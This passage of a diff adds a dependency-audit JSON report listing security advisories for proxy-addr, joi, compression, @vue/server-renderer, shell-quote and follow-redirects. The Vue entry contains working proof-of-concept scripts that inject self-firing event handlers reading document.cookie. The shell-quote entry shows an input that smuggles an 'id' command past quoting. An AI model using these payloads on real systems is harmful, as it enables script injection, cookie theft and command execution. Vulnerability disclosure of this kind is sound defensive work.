+      "overview": "### Impact\n\n`proxy-addr` determines which network hops are trusted proxies so that `X-Forwarded-For` can be believed. When an application configures a trust subnet as an IPv4-mapped IPv6 address with a short prefix, such as `::ffff:10.0.0.0/8` (the correct spelling is `::ffff:10.0.0.0/104`), the subnet compiles with all-zero leading bits and matches every IPv4 address instead of the block it names. The same happens for any IPv6 trust subnet with zero leading bits, such as `::/1`.\n\nEvery unauthenticated client is then trusted as a proxy at hop 0, so `proxyaddr(req, trust)`, and therefore `req.ip` and `req.ips` in Express, returns whatever the client sends in `X-Forwarded-For`. This defeats IP-based access control, rate limiting, geolocation, and audit logging. The misconfiguration compiles without any error, and the same block written correctly behaves correctly, so the difference is not visible from the configuration.\n\n### Patches\n\nUpgrade to `proxy-addr` 2.0.8. An IPv4 address now matches an IPv6 trust subnet only when that subnet is a genuine IPv4-mapped subnet whose prefix covers the mapped marker.\n\n### Workarounds\n\nWrite IPv4 trust subnets in plain IPv4 notation (for example `10.0.0.0/8`). If IPv4-mapped IPv6 notation is required, use the full form so the prefix covers the mapped marker (for example `::ffff:10.0.0.0/104` for the `10.0.0.0/8` block).",
+      "reported_by": null,
+      "title": "proxy-addr vulnerable to IP spoofing via IPv4-mapped IPv6 trust subnet",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-90711"
+      ],
+      "access": "public",
+      "severity": "critical",
+      "module_name": "proxy-addr",
+      "vulnerable_versions": ">=1.1.0 <2.0.8",
+      "github_advisory_id": "GHSA-jqcg-44mw-7w3h",
+      "recommendation": "Upgrade to version 2.0.8 or later",
+      "patched_versions": ">=2.0.8",
+      "updated": "2026-10-05T23:30:27.000Z",
+      "cvss": {
+        "score": 9.1,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N"
+      },
+      "cwe": [
+        "CWE-290",
+        "CWE-348",
+        "CWE-697"
+      ],
+      "url": "https://github.com/advisories/GHSA-jqcg-44mw-7w3h"
+    },
+    "1241211": {
+      "findings": [
+        {
+          "version": "18.2.8",
+          "paths": [
+            "apps\\mini-program > @tarojs/plugin-platform-weapp@4.3.0 > @tarojs/service@4.3.0 > joi@18.2.8"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://nvd.nist.gov/vuln/detail/CVE-2026-90771\n- https://github.com/hapijs/joi/issues/3150\n- https://github.com/hapijs/joi/commit/5b8333c9177e08b4ef4ed02903c2d657084e7afb\n- https://github.com/hapijs/joi\n- https://github.com/hapijs/joi/blob/v18.2.8/lib/messages.js\n- https://www.vulncheck.com/advisories/joi-before-17.13.8-and-18.2.9-prototype-pollution-via-messages\n- https://github.com/hapijs/joi/pull/3151\n- https://github.com/hapijs/joi/pull/3153\n- https://github.com/hapijs/joi/commit/1d2001cad9971327a62c9fd8eb1afec20cd784d2\n- https://github.com/hapijs/joi/releases/tag/v17.13.8\n- https://github.com/hapijs/joi/releases/tag/v18.2.9\n- https://github.com/advisories/GHSA-wr44-6hxh-3jwq",
+      "created": "2026-09-13T12:31:12.000Z",
+      "id": 1241211,
+      "npm_advisory_id": null,
+      "overview": "joi before versions 17.13.8 and 18.2.9 contains a prototype pollution vulnerability in the messages compilation function that accepts __proto__ as an error code. Attackers can supply __proto__ keys in custom messages to replace the returned object's prototype, breaking downstream code relying on Object.prototype methods.",
+      "reported_by": null,
+      "title": "joi messages compilation allows prototype replacement through __proto__ error codes",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-90771"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "joi",
+      "vulnerable_versions": ">=18.0.0 <18.2.9",
+      "github_advisory_id": "GHSA-wr44-6hxh-3jwq",
+      "recommendation": "Upgrade to version 18.2.9 or later",
+      "patched_versions": ">=18.2.9",
+      "updated": "2026-10-05T23:29:53.000Z",
+      "cvss": {
+        "score": 3.7,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:L/A:N"
+      },
+      "cwe": [
+        "CWE-1321"
+      ],
+      "url": "https://github.com/advisories/GHSA-wr44-6hxh-3jwq"
+    },
+    "1241221": {
+      "findings": [
+        {
+          "version": "1.8.1",
+          "paths": [
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > compression@1.8.1",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > compression@1.8.1"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/expressjs/compression/security/advisories/GHSA-vc2v-76pw-4v95\n- https://nvd.nist.gov/vuln/detail/CVE-2026-87776\n- https://github.com/expressjs/compression/commit/151f63e91e1b64f8fb0b064e19321a4f28db6bff\n- https://cna.openjsf.org/security-advisories.html\n- https://github.com/expressjs/compression/releases/tag/v1.8.2\n- https://github.com/advisories/GHSA-vc2v-76pw-4v95",
+      "created": "2026-10-05T23:28:01.000Z",
+      "id": 1241221,
+      "npm_advisory_id": null,
+      "overview": "### Impact\n\nA vulnerability in compression `< 1.8.2` allows an attacker to trigger a Denial of Service (DoS) by disconnecting while a compressed response is being sent. When the client aborts the connection before the response finishes, the zlib stream created to compress that response is never destroyed, so each aborted compressed response leaks its native zlib memory. Repeated aborted requests can exhaust available memory. All applications using compression are affected.\n\n### Patches\n\nUsers should upgrade to `1.8.2`.\n\n### Workarounds\n\nNone.",
+      "reported_by": null,
+      "title": "compression vulnerable to Denial of Service via memory leak on premature response close",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-87776"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "compression",
+      "vulnerable_versions": "<1.8.2",
+      "github_advisory_id": "GHSA-vc2v-76pw-4v95",
+      "recommendation": "Upgrade to version 1.8.2 or later",
+      "patched_versions": ">=1.8.2",
+      "updated": "2026-10-05T23:28:02.000Z",
+      "cvss": {
+        "score": 7.5,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+      },
+      "cwe": [
+        "CWE-401",
+        "CWE-459"
+      ],
+      "url": "https://github.com/advisories/GHSA-vc2v-76pw-4v95"
+    },
+    "1241259": {
+      "findings": [
+        {
+          "version": "3.5.40",
+          "paths": [
+            "apps\\admin > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @feige/ui@link:../../packages/ui > @feige/i18n@link:../../packages/i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @feige/ui@link:../../packages/ui > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @sentry/vue@9.47.1 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @sentry/vue@9.47.1 > pinia@4.0.2 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > element-plus@2.14.7 > @element-plus/icons-vue@2.3.2 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > @vueuse/shared@15.0.0 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > element-plus@2.14.7 > @vueuse/core@15.0.0 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > element-plus@2.14.7 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > pinia@4.0.2 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > vue-i18n@11.4.8 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > vue-router@4.6.4 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\admin > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > @tarojs/components@4.3.0 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > vue-loader@17.4.2 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > @tarojs/plugin-framework-vue3@4.3.0 > @vitejs/plugin-vue@6.0.9 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > @tarojs/components@4.3.0 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > pinia@4.0.2 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "apps\\mini-program > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "packages\\i18n > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "packages\\i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "packages\\ui > @feige/i18n@link:../i18n > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "packages\\ui > @feige/i18n@link:../i18n > vue-i18n@11.4.8 > vue@3.5.40 > @vue/server-renderer@3.5.40",
+            "packages\\ui > vue@3.5.40 > @vue/server-renderer@3.5.40"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vuejs/core/security/advisories/GHSA-g2v6-rqmx-r4w6\n- https://github.com/vuejs/core/pull/15266\n- https://github.com/vuejs/core/commit/a2b40db9a83b36ed9da3a16403cf8f040262d73f\n- https://github.com/vuejs/core/releases/tag/v3.5.42\n- https://github.com/vuejs/core/releases/tag/v3.6.0-rc.6\n- https://github.com/advisories/GHSA-g2v6-rqmx-r4w6",
+      "created": "2026-10-05T22:50:55.000Z",
+      "id": 1241259,
+      "npm_advisory_id": null,
+      "overview": "## Description\n\n`@vue/server-renderer` was investigated specifically because it's the one place in Vue where template rendering output becomes a real HTTP response body -- a genuine server-side trust boundary, unlike client-side rendering which only ever affects the same browser session that's already running the app's own JS.\n\n`ssrRenderAttrs()` (in `packages/server-renderer/src/helpers/ssrRenderAttrs.ts`) is what compiled SSR output calls for something like `<div v-bind=\"userObject\">`. It loops over the object's own keys and, for each one, renders it as an HTML attribute:\n\n```ts\nexport function ssrRenderDynamicAttr(\n  key: string,\n  value: unknown,\n  tag?: string,\n): string {\n  if (!isRenderableAttrValue(value)) {\n    return ``\n  }\n  const attrKey = ...\n  if (isBooleanAttr(attrKey) || ...) {\n    return includeBooleanAttr(value) ? ` ${attrKey}` : ``\n  } else if (isSSRSafeAttrName(attrKey)) {\n    return value === '' ? ` ${attrKey}` : ` ${attrKey}=\"${escapeHtml(value)}\"`\n  } else {\n    console.warn(`[@vue/server-renderer] Skipped rendering unsafe attribute name: ${attrKey}`)\n    return ``\n  }\n}\n```\n\nThe value always goes through `escapeHtml()` -- that part is correctly and consistently applied everywhere in this file. But the attribute name (`attrKey`) is only checked against a character blacklist, then spliced directly into the output with no escaping of its own:\n\n```ts\n// packages/shared/src/domAttrConfig.ts\nconst unsafeAttrCharRE = /[>/=\"'\\u0009\\u000a\\u000c\\u0020]/\n\nexport function isSSRSafeAttrName(name: string): boolean {\n  if (attrValidationCache.hasOwnProperty(name)) {\n    return attrValidationCache[name]\n  }\n  const isUnsafe = unsafeAttrCharRE.test(name)\n  if (isUnsafe) {\n    console.error(`unsafe attribute name: ${name}`)\n  }\n  return (attrValidationCache[name] = !isUnsafe)\n}\n```\n\nThat blacklist covers: `>`, `/`, `=`, `\"`, apostrophe, tab (U+0009), line feed (U+000A), form feed (U+000C), and space (U+0020). It does not cover U+000D -- carriage return (CR, written as `\\r` in JS).\n\nThat matters because of how browsers actually parse HTML. Per the WHATWG HTML parsing spec, the very first step (\"preprocessing the input stream\") converts every `\\r` not followed by `\\n` into a `\\n` before the tokenizer even starts. So a raw `\\r` sitting inside what Vue intends as a single attribute name gets turned into a real line feed by the browser -- and a line feed is one of the characters that terminates an attribute name and starts a new one. The blacklist checks the string as Vue sees it before the browser gets to reinterpret it, and that's exactly the gap.\n\nBelow is a fresh clone of this repo, confirming the exact commit, the exact vulnerable line, and zero modification to the source:\n\n<img width=\"781\" height=\"336\" alt=\"poc1\" src=\"https://github.com/user-attachments/assets/f4b92955-9a8f-4700-8c51-38ee46912de8\" />\n\n## Prrof\n\nThe real, unmodified  ssrRenderAttrs()  from the published  @vue/server-renderer@3.5.41  package was tested. The source at HEAD and the upcoming  v3.6.0-rc.2  tag were also checked, and the same vulnerable regular expression was present in both; no branch containing a fix was identified.\n\nFull script, saved as `poc.mjs` (GitHub doesn't let me attach `.mjs` directly, so the complete file is here):\n\n```js\nimport { ssrRenderAttrs } from '@vue/server-renderer';\nimport { parseFragment } from 'parse5';\n\n// This is exactly what compiled SSR output calls for `<div v-bind=\"userObject\">`\n// -- the real, unmodified, published ssrRenderAttrs function.\n// Full attack chain: the key itself contains ONLY letters, digits, and a\n// bare \\r (carriage return) -- no '>', '/', '=', '\"', \"'\", tab, LF, FF, or\n// space anywhere, so isSSRSafeAttrName() considers it fully safe. The value\n// is attacker-controlled JavaScript, delivered as the genuine value of the\n// LAST \\r-separated fragment, which Vue's own template naturally appends via\n// `=\"${escapeHtml(value)}\"` immediately after the key.\nconst maliciousKey = 'x\\rautofocus\\ronfocus';\nconst props = {\n  [maliciousKey]: 'alert(document.cookie)',\n};\n\nconst rawAttrString = ssrRenderAttrs(props);\nconsole.log('=== Raw string produced by the real ssrRenderAttrs() ===');\nconsole.log(JSON.stringify(rawAttrString));\nconsole.log();\nconsole.log('=== As it would literally appear in the HTML response ===');\nconsole.log(rawAttrString.replace(/\\r/g, '\\\\r').replace(/\\n/g, '\\\\n\\n'));\n\nconst fullHtml = `<div${rawAttrString}>content</div>`;\nconsole.log();\nconsole.log('=== Full element HTML ===');\nconsole.log(JSON.stringify(fullHtml));\n\n// Now parse this EXACT output with parse5 -- a real, spec-compliant HTML5\n// parser (the same parsing algorithm real browsers implement, including the\n// \\r\\n -> \\n input-preprocessing normalization step).\nconst fragment = parseFragment(fullHtml);\nconst div = fragment.childNodes.find(n => n.tagName === 'div');\nconsole.log();\nconsole.log('=== How a real HTML5 parser (parse5) actually interprets this ===');\nconsole.log('Attributes parsed on the <div>:');\nfor (const attr of div.attrs) {\n  console.log(`  ${JSON.stringify(attr.name)} = ${JSON.stringify(attr.value)}`);\n}\n\nconst injectedHandler = div.attrs.find(a => a.name === 'onfocus');\nconst injectedAutofocus = div.attrs.find(a => a.name === 'autofocus');\nconsole.log();\nif (injectedHandler && injectedAutofocus) {\n  console.log('*** CONFIRMED: real, separate \"autofocus\" and \"onfocus\" attributes were parsed out ***');\n  console.log(`*** onfocus value: ${JSON.stringify(injectedHandler.value)} ***`);\n  console.log('*** This element will execute the attacker JS automatically on page load, no user interaction needed. ***');\n} else {\n  console.log('Not confirmed.');\n}\n```\n\nThis is a fresh `npm install vue@3.5.41 @vue/server-renderer@3.5.41 parse5` -- the real, currently-published packages, not anything modified:\n\n<img width=\"831\" height=\"531\" alt=\"poc2\" src=\"https://github.com/user-attachments/assets/ea350948-4c93-45a3-b21a-f21dc7f90d29\" />\n\nReal, captured output:\n\n```\n=== Raw string produced by the real ssrRenderAttrs() ===\n\" x\\rautofocus\\ronfocus=\\\"alert(document.cookie)\\\"\"\n\n=== Full element HTML ===\n\"<div x\\rautofocus\\ronfocus=\\\"alert(document.cookie)\\\">content</div>\"\n\n=== How a real HTML5 parser (parse5) actually interprets this ===\nAttributes parsed on the <div>:\n  \"x\" = \"\"\n  \"autofocus\" = \"\"\n  \"onfocus\" = \"alert(document.cookie)\"\n\n*** CONFIRMED: real, separate \"autofocus\" and \"onfocus\" attributes were parsed out ***\n*** onfocus value: \"alert(document.cookie)\" ***\n```\n\n<img width=\"834\" height=\"897\" alt=\"poc3\" src=\"https://github.com/user-attachments/assets/a92f9c5b-e30d-4968-9ec1-8969628c6437\" />\n<img width=\"834\" height=\"896\" alt=\"poc4\" src=\"https://github.com/user-attachments/assets/a397cd3f-8eb3-49af-9604-a31a8bcdb2ea\" />\n\nThe single attribute name Vue intended to render safely -- `x\\rautofocus\\ronfocus` -- gets parsed by any real browser as three separate things: an empty `x` attribute, a real `autofocus` boolean attribute, and a real `onfocus=\"alert(document.cookie)\"` event handler. `autofocus` means the element receives focus automatically on page load, which fires the `focus` event immediately, which runs the injected JavaScript -- no click, no hover, no user interaction of any kind required.\n\nThis behavior was confirmed not to be specific to the payload by first isolating the mechanism with a minimal case (`\"foo\\rbar\"` as the key, no other special characters at all), which parse5 also split into two genuine separate attributes (`foo=\"\"` and `bar=\"...\"`), before building the full self-triggering payload above.\n\nTo go beyond the parser-level proof, there is a second script that calls the real `ssrRenderAttrs()`, captures its exact return value programmatically, and writes that unmodified byte sequence directly into an HTML file on disk -- no HTML was hand-typed anywhere in this step. Full script, saved as `generate_real_poc.mjs`:\n\n```js\nimport { ssrRenderAttrs } from '@vue/server-renderer';\nimport fs from 'fs';\n\n// This is the ACTUAL, unmodified ssrRenderAttrs() from the real, installed\n// @vue/server-renderer@3.5.41 -- nothing hand-typed below this line is HTML,\n// it is Vue's own function's real return value, captured programmatically.\nconst maliciousKey = 'x\\rsrc\\ronerror';\nconst props = { [maliciousKey]: 'alert(\"REAL Vue SSR output executed this -- cookie: \" + document.cookie)' };\n\nconst vueOutput = ssrRenderAttrs(props);\n\nconsole.log('=== Vue\\'s real ssrRenderAttrs() returned exactly this string ===');\nconsole.log(JSON.stringify(vueOutput));\n\n// Build the full page around Vue's UNMODIFIED output -- the <img ...> tag\n// content between the angle brackets is copied byte-for-byte from vueOutput,\n// not retyped.\nconst html = `<!DOCTYPE html>\n<html>\n<head><title>Vue SSR PoC -- byte-for-byte Vue output</title></head>\n<body>\n<h3>Everything inside the &lt;img&gt; tag below was written to this file\nprogrammatically from the real return value of <code>ssrRenderAttrs()</code>\nin the actual installed <code>@vue/server-renderer@3.5.41</code> package.\nNo HTML was hand-typed for the tag itself.</h3>\n<p>Exact JSON-escaped string Vue's function returned (see generate_real_poc.mjs, run right before this file was written):</p>\n<pre id=\"vue-output-proof\">${vueOutput.replace(/</g, '&lt;')}</pre>\n<hr>\n<img${vueOutput}>\n</body>\n</html>\n`;\n\nconst outPath = '/Users/onevilx/Desktop/vue-ssr-xss-poc-real.html';\nfs.writeFileSync(outPath, html);\nconsole.log('\\nWrote', outPath);\nconsole.log('Bytes inside the <img...> tag are Vue\\'s real, unmodified return value.');\n```\n\nOpening that generated file in a real browser fires the payload automatically:\n\n<img width=\"1666\" height=\"449\" alt=\"poc5\" src=\"https://github.com/user-attachments/assets/251bd830-634f-4cd0-bf79-849bbc07ec9a\" />\n\nDev tools on that same page confirm the browser genuinely parsed three separate attributes (`x`, `src`, `onerror`), matching the on-page proof text that was written directly from Vue's real return value:\n\n<img width=\"1348\" height=\"400\" alt=\"poc6\" src=\"https://github.com/user-attachments/assets/b19d6ff0-ecaa-45f3-9149-9f3d0d4faacb\" />\n\nWhether this affects client-side (non-SSR) Vue rendering was also checked: it doesn't, and I want to be upfront about that limit too. Client-side Vue sets dynamic attributes via the DOM `setAttribute()` API, which validates the name against the HTML QName grammar and throws a `DOMException` for characters like `\"` (I found an existing, unrelated open issue -- #13944 -- that confirms this behavior). That's a fundamentally different code path with its own validation, and I have not found a way to reach this specific bug through it. This is specifically and only an `@vue/server-renderer` (SSR) issue.\n\n## Impact\n\nThis requires an application to bind an object whose keys (not just values) come from a source the developer doesn't fully control, via `v-bind=\"object\"` or the equivalent compiled form. I want to be honest about how common that is: binding untrusted values into attributes is the standard, everyday Vue pattern that's already safely handled by `escapeHtml()`. Binding untrusted keys is less universal, but it's a real, documented, supported Vue feature, not a misuse of the framework -- and it's exactly the scenario `isSSRSafeAttrName()` exists to defend, which tells me it's already inside your own threat model for this file, just not fully closed. Realistic examples: a CMS or form-builder feature where field/attribute names are configurable by a less-trusted role and gets rendered via SSR to other users; a component that spreads a validated-elsewhere config object onto a root element; any dynamic-attributes helper that takes a plain object where both keys and values may originate from external data (a database record, an API response, a query string parsed into an object).\n\nWhere it's reachable, the impact is a complete, self-triggering stored XSS in server-rendered HTML -- the injected `autofocus`/`onfocus` payload runs the moment the page loads, for every visitor who receives that server-rendered output, with no interaction needed. That's a real trust-boundary break in a security-relevant helper whose entire job is making data safe to render.\n\n## Suggested fix\n\nAdd U+000D (carriage return) to `unsafeAttrCharRE` in `packages/shared/src/domAttrConfig.ts`:\n\n```ts\nconst unsafeAttrCharRE = /[>/=\"'\\u0009\\u000a\\u000c\\u000d\\u0020]/\n```\n\nDouble-checking against the full WHATWG \"ASCII whitespace\" definition (tab, LF, FF, CR, space -- all five) rather than enumerating characters one at a time would help, since that's exactly the kind of list that's easy to leave a gap in, which is what happened here.",
+      "reported_by": null,
+      "title": "@vue/server-renderer: XSS via missing CR in attribute-name blacklist",
+      "metadata": null,
+      "cves": [],
+      "access": "public",
+      "severity": "high",
+      "module_name": "@vue/server-renderer",
+      "vulnerable_versions": "<3.5.42",
+      "github_advisory_id": "GHSA-g2v6-rqmx-r4w6",
+      "recommendation": "Upgrade to version 3.5.42 or later",
+      "patched_versions": ">=3.5.42",
+      "updated": "2026-10-05T22:50:56.000Z",
+      "cvss": {
+        "score": 7.2,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N"
+      },
+      "cwe": [
+        "CWE-79",
+        "CWE-116"
+      ],
+      "url": "https://github.com/advisories/GHSA-g2v6-rqmx-r4w6"
+    },
+    "1241332": {
+      "findings": [
+        {
+          "version": "1.10.0",
+          "paths": [
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > launch-editor@2.14.1 > shell-quote@1.10.0",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > launch-editor@2.14.1 > shell-quote@1.10.0"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/ljharb/shell-quote/security/advisories/GHSA-pqg4-j6r4-53mv\n- https://nvd.nist.gov/vuln/detail/CVE-2026-102422\n- https://github.com/ljharb/shell-quote/commit/6002b2ed90c6b83095eb272b6b0adaf3a172b0bc\n- https://github.com/advisories/GHSA-pqg4-j6r4-53mv",
+      "created": "2026-10-06T13:40:36.000Z",
+      "id": 1241332,
+      "npm_advisory_id": null,
+      "overview": "### Impact\n\n`quote()` emits a `{ comment }` token as `#` followed by its text, which comments out the rest of the shell line, including the opening quote of any later string token. A line terminator in that later string ends the comment, and the rest of the string is parsed as shell input:\n\n```js\nquote(['echo', 'ok', { comment: 'x' }, 'a\\nid;#']);\n// echo ok #x 'a\n// id;#'\n```\n\nPassed to `sh`, `bash`, `dash`, `ksh`, or `zsh`, this runs `id`.\n\n`parse()` emits a comment token for a `#` in the middle of a word (for example `http://example.com/#frag`), so callers that combine `parse()` output with another untrusted string, such as `quote(parse(untrustedCommand).concat(untrustedArg))`, are affected. The fix for CVE-2026-9277 rejected line terminators in the comment's own text, but not in the tokens after it.\n\nExploitation requires an attacker-controlled string containing a line terminator that follows a `{ comment }` token in the same `quote()` call.\n\n### Patches\n\nFixed in v1.11.0: `quote()` throws a `TypeError` when a string after a `{ comment }` token contains a line terminator (`\\n`, `\\r`, U+2028, or U+2029).\n\n### Workarounds\n\nDrop every token after a `{ comment }` token before calling `quote()`, or reject line terminators in untrusted strings. Separately, do not append other shell text after `quote()` output that contains a comment, since the comment swallows it.",
+      "reported_by": null,
+      "title": "shell-quote: `quote()` command injection via a line terminator in a token after a `{ comment }` token",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-102422"
+      ],
+      "access": "public",
+      "severity": "critical",
+      "module_name": "shell-quote",
+      "vulnerable_versions": ">=1.8.4 <1.11.0",
+      "github_advisory_id": "GHSA-pqg4-j6r4-53mv",
+      "recommendation": "Upgrade to version 1.11.0 or later",
+      "patched_versions": ">=1.11.0",
+      "updated": "2026-10-06T13:40:37.000Z",
+      "cvss": {
+        "score": 8.1,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H"
+      },
+      "cwe": [
+        "CWE-78"
+      ],
+      "url": "https://github.com/advisories/GHSA-pqg4-j6r4-53mv"
+    },
+    "1242604": {
+      "findings": [
+        {
+          "version": "1.16.0",
+          "paths": [
+            "apps\\mini-program > @tarojs/components@4.3.0 > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > http-proxy-middleware@2.0.10 > http-proxy@1.18.1 > follow-redirects@1.16.0",
+            "apps\\mini-program > @tarojs/taro@4.3.0 > webpack-dev-server@5.2.6 > http-proxy-middleware@2.0.10 > http-proxy@1.18.1 > follow-redirects@1.16.0"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/follow-redirects/follow-redirects/security/advisories/GHSA-q3jh-wrc6-jgq8\n- https://github.com/follow-redirects/follow-redirects/commit/9865ca45490e4d0f7b6944870318408344570aff\n- https://github.com/follow-redirects/follow-redirects/releases/tag/v1.16.1\n- https://github.com/advisories/GHSA-q3jh-wrc6-jgq8",
+      "created": "2026-10-20T17:58:04.000Z",
+      "id": 1242604,
+      "npm_advisory_id": null,
+      "overview": "### Summary\nfollow-redirects removes sensitive credential headers (Authorization, Proxy-Authorization, Cookie, and any caller-declared `sensitiveHeaders`) before following a redirect that crosses to a different host or downgrades to a less secure protocol. The removal routine iterates the caller's headers container with `for...in` and matches header names against a filter. This assumes the headers container is a plain object keyed by header names. Node's underlying `http.request`, which follow-redirects is a drop-in replacement for, also accepts headers as an alternating array of names and values. For an array, `for...in` yields the numeric indices `\"0\"`, `\"1\"`, `\"2\"` and so on, which never match a header-name filter, so nothing is removed. An application that sends array-form headers and follows an attacker-controlled cross-origin redirect therefore forwards its Authorization, Cookie, and Proxy-Authorization headers verbatim to the attacker-controlled destination, with no error or warning. The `sensitiveHeaders` option added to fix CVE-2026-40895 / GHSA-r4q5-vmmm-2653 is equally ineffective, because it relies on the same helper. This is an unauthenticated confidentiality vulnerability: any remote server the victim application contacts can harvest the victim's credential headers by responding with a cross-origin redirect.\n\n### Details\nThe cross-origin credential-stripping control is implemented by `removeMatchingHeaders(regex, headers)` at `index.js:630-640`:\n\n```js\nfunction removeMatchingHeaders(regex, headers) {\n  var lastValue;\n  for (var header in headers) {          // for...in over an ARRAY yields \"0\",\"1\",\"2\"...\n    if (regex.test(header)) {            // the header-name filter never matches a numeric index\n      lastValue = headers[header];\n      delete headers[header];\n    }\n  }\n  return (lastValue === null || typeof lastValue === \"undefined\") ?\n    undefined : String(lastValue).trim();\n}\n```\n\nIt is invoked from `_processResponse` for three purposes, all with the caller-supplied `this._options.headers`:\n\n- `index.js:490` - strip the credential filter (`this._headerFilter`, which covers the built-in list Authorization/Proxy-Authorization/Cookie plus any `sensitiveHeaders`) when the redirect crosses origin or downgrades protocol.\n- `index.js:470` - strip the `Host` header (`/^host$/i`).\n- `index.js:466` - strip `content-*` headers when a 301/302/303 converts POST to GET.\n\nThe caller-supplied headers container is passed straight through to each redirected request via `nativeProtocol.request(this._options)` at `index.js:352`. `_sanitizeOptions` (index.js:300-331) only replaces `options.headers` when it is falsy, so an array is left untouched.\n\nNode's `http.request` accepts `options.headers` as an alternating array of names and values (for example `[\"Authorization\", \"Bearer ...\", \"Cookie\", \"session=...\"]`). This is a supported way to control header ordering and duplication. For such an array, `for (var header in headers)` iterates the numeric indices `\"0\"`, `\"1\"`, `\"2\"`, and the header-name regex never matches any of them, so `removeMatchingHeaders` deletes nothing. Every one of the three strip operations above silently no-ops:\n\n- The built-in credential headers (Authorization, Cookie, Proxy-Authorization) are forwarded to the cross-origin redirect target.\n- Any `sensitiveHeaders` the caller declared are forwarded too.\n- The stale `Host` of the previous origin is re-sent to the new origin.\n- On a POST-to-GET redirect the `content-*` headers are retained, leaving `Content-Length` inconsistent with the now-empty body.\n\nThe primary and highest-impact consequence is disclosure of credential headers. The stale `Host` re-send and the `Content-Length` inconsistency are secondary correctness defects arising from the same root cause.\n\nRoot-cause history: the `for...in`-based `removeMatchingHeaders` used for the built-in credential strip has been present since the cross-host Authorization drop was introduced (commit `724087d`, first released in v1.11.0) and is unchanged through 1.16.0. The `sensitiveHeaders` layer was introduced in 1.16.0 (commit `844c4d3`). The behavior was verified directly on both 1.15.11 and 1.16.0.\n\nSuggested remediation: handle or explicitly reject Node's array-form headers. The strictest fix is to detect `Array.isArray(options.headers)` in `_sanitizeOptions` and throw a clear `TypeError` instructing callers to pass an object, so misuse fails loudly instead of silently downgrading security. If array support is desired, extend `removeMatchingHeaders` to walk the array in name/value pairs:\n\n```js\nfunction removeMatchingHeaders(regex, headers) {\n  if (Array.isArray(headers)) {\n    var lastValue;\n    for (var i = 0; i < headers.length; i += 2) {\n      if (regex.test(headers[i])) { lastValue = headers[i + 1]; headers.splice(i, 2); i -= 2; }\n    }\n    return (lastValue === null || typeof lastValue === \"undefined\") ? undefined : String(lastValue).trim();\n  }\n  // existing object logic\n}\n```\n\nApply the same guard to the `Host` and `content-*` removal paths. Add regression tests that exercise 